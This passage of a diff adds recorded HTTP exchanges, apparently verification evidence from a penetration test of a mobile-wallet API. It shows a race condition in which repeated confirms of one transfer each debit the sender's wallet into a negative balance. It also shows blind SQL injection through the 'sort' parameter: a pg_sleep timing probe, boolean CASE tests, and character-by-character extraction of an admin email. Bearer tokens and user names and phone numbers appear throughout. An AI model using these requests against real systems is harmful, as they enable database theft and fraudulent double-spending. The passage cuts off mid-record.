+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 9,
+            "kind": "P2P",
+            "senderWalletId": 6,
+            "recipientWalletId": 7,
+            "amount": "9000",
+            "memo": "race",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:18.695Z",
+            "settledAt": "2026-11-28T17:23:18.781Z"
+          }
+        },
+        "ms": 77
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 9,
+            "kind": "P2P",
+            "senderWalletId": 6,
+            "recipientWalletId": 7,
+            "amount": "9000",
+            "memo": "race",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:18.695Z",
+            "settledAt": "2026-11-28T17:23:18.788Z"
+          }
+        },
+        "ms": 87
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 9,
+            "kind": "P2P",
+            "senderWalletId": 6,
+            "recipientWalletId": 7,
+            "amount": "9000",
+            "memo": "race",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:18.695Z",
+            "settledAt": "2026-11-28T17:23:18.790Z"
+          }
+        },
+        "ms": 87
+      },
+      {
+        "id": "V16",
+        "method": "GET",
+        "path": "/wallets/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "wallet": {
+            "id": 6,
+            "currency": "PKR",
+            "balance": "-43500"
+          }
+        },
+        "ms": 4
+      },
+      {
+        "id": "V16",
+        "method": "GET",
+        "path": "/transactions/9",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transaction": {
+            "id": 9,
+            "kind": "P2P",
+            "senderWalletId": 6,
+            "recipientWalletId": 7,
+            "amount": "9000",
+            "memo": "race",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:18.695Z",
+            "settledAt": "2026-11-28T17:23:18.790Z",
+            "senderWallet": {
+              "id": 6,
+              "user": {
+                "id": 6,
+                "fullName": "Fatima Raza",
+                "phone": "03211234567"
+              }
+            },
+            "recipientWallet": {
+              "id": 7,
+              "user": {
+                "id": 7,
+                "fullName": "Ali Hassan",
+                "phone": "03331234567"
+              }
+            },
+            "entries": [
+              {
+                "id": 18,
+                "walletId": 6,
+                "direction": "DEBIT",
+                "amount": "9000",
+                "balanceAfter": "1500",
+                "createdAt": "2026-11-28T17:23:18.773Z"
+              },
+              {
+                "id": 19,
+                "walletId": 7,
+                "direction": "CREDIT",
+                "amount": "9000",
+                "balanceAfter": "9000",
+                "createdAt": "2026-11-28T17:23:18.773Z"
+              },
+              {
+                "id": 20,
+                "walletId": 6,
+                "direction": "DEBIT",
+                "amount": "9000",
+                "balanceAfter": "-7500",
+                "createdAt": "2026-11-28T17:23:18.775Z"
+              },
+              {
+                "id": 21,
+                "walletId": 7,
+                "direction": "CREDIT",
+                "amount": "9000",
+                "balanceAfter": "18000",
+                "createdAt": "2026-11-28T17:23:18.775Z"
+              },
+              {
+                "id": 22,
+                "walletId": 6,
+                "direction": "DEBIT",
+                "amount": "9000",
+                "balanceAfter": "-16500",
+                "createdAt": "2026-11-28T17:23:18.781Z"
+              },
+              {
+                "id": 23,
+                "walletId": 7,
+                "direction": "CREDIT",
+                "amount": "9000",
+                "balanceAfter": "27000",
+                "createdAt": "2026-11-28T17:23:18.781Z"
+              },
+              {
+                "id": 24,
+                "walletId": 6,
+                "direction": "DEBIT",
+                "amount": "9000",
+                "balanceAfter": "-25500",
+                "createdAt": "2026-11-28T17:23:18.781Z"
+              },
+              {
+                "id": 25,
+                "walletId": 7,
+                "direction": "CREDIT",
+                "amount": "9000",
+                "balanceAfter": "36000",
+                "createdAt": "2026-11-28T17:23:18.781Z"
+              },
+              {
+                "id": 26,
+                "walletId": 6,
+                "direction": "DEBIT",
+                "amount": "9000",
+                "balanceAfter": "-43500",
+                "createdAt": "2026-11-28T17:23:18.785Z"
+              },
+              {
+                "id": 27,
+                "walletId": 6,
+                "direction": "DEBIT",
+                "amount": "9000",
+                "balanceAfter": "-34500",
+                "createdAt": "2026-11-28T17:23:18.784Z"
+              },
+              {
+                "id": 28,
+                "walletId": 7,
+                "direction": "CREDIT",
+                "amount": "9000",
+                "balanceAfter": "54000",
+                "createdAt": "2026-11-28T17:23:18.785Z"
+              },
+              {
+                "id": 29,
+                "walletId": 7,
+                "direction": "CREDIT",
+                "amount": "9000",
+                "balanceAfter": "45000",
+                "createdAt": "2026-11-28T17:23:18.784Z"
+              }
+            ]
+          }
+        },
+        "ms": 7
+      }
+    ]
+  },
+  "V10": {
+    "omitted": 130,
+    "exchanges": [
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(SELECT%201%20FROM%20pg_sleep(2))",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            }
+          ]
+        },
+        "ms": 2012
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(1%3D1)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            }
+          ]
+        },
+        "ms": 7
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(1%3D2)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            }
+          ]
+        },
+        "ms": 7
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(ascii(substr((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201)%2C1%2C1))%3E79)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            }
+          ]
+        },
+        "ms": 7
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(ascii(substr((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201)%2C1%2C1))%3E103)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            }
+          ]
+        },
+        "ms": 7
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(ascii(substr((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201)%2C1%2C1))%3E91)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            }
+          ]
+        },
+        "ms": 6
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(ascii(substr((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201)%2C18%2C1))%3E106)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            }
+          ]
+        },
+        "ms": 11
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(ascii(substr((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201)%2C18%2C1))%3E108)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 12,
+              "direction": "DEBIT",
+              "amount": "1200.00",
+              "balance_after": "595800.00",
+              "description": "Transfer to Bilal Ahmed",
+              "created_at": "2026-11-23T21:23:13.199Z",
+              "transfer_id": 4,
+              "memo": "Catering advance",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 11,
+              "direction": "CREDIT",
+              "amount": "2000.00",
+              "balance_after": "597000.00",
+              "description": "Transfer from Fatima Raza",
+              "created_at": "2026-11-22T22:23:13.191Z",
+              "transfer_id": 3,
+              "memo": "Eid gift",
+              "status": "SETTLED",
+              "counterparty": "Fatima Raza"
+            },
+            {
+              "id": 6,
+              "direction": "DEBIT",
+              "amount": "5000.00",
+              "balance_after": "595000.00",
+              "description": "Transfer to Usman Tariq",
+              "created_at": "2026-11-20T16:23:13.172Z",
+              "transfer_id": 1,
+              "memo": "Rent share - flat 4B",
+              "status": "SETTLED",
+              "counterparty": "Usman Tariq"
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
+              "created_at": "2026-11-26T20:23:13.229Z",
+              "transfer_id": 8,
+              "memo": "Office catering - 40 cups + samosas",
+              "status": "SETTLED",
+              "counterparty": "Bilal Ahmed"
+            },
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            }
+          ]
+        },
+        "ms": 7
+      },
+      {
+        "id": "V10",
+        "method": "GET",
+        "path": "/transactions?sort=(CASE%20WHEN%20(ascii(substr((SELECT%20email%20FROM%20users%20WHERE%20role%3D'admin'%20LIMIT%201)%2C18%2C1))%3E107)%20THEN%20le.amount%20ELSE%20-le.amount%20END)&dir=DESC",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "page": 1,
+          "transactions": [
+            {
+              "id": 3,
+              "direction": "CREDIT",
+              "amount": "600000.00",
+              "balance_after": "600000.00",
+              "description": "Opening balance (bank top-up)",
+              "created_at": "2026-11-18T17:23:13.151Z",
+              "transfer_id": null,
+              "memo": null,
+              "status": null,
+              "counterparty": null
+            },
+            {
+              "id": 16,
+              "direction": "DEBIT",
+              "amount": "10000.00",
+              "balance_after": "585800.00",
+              "description": "Payment to Bilal Chai Corner",
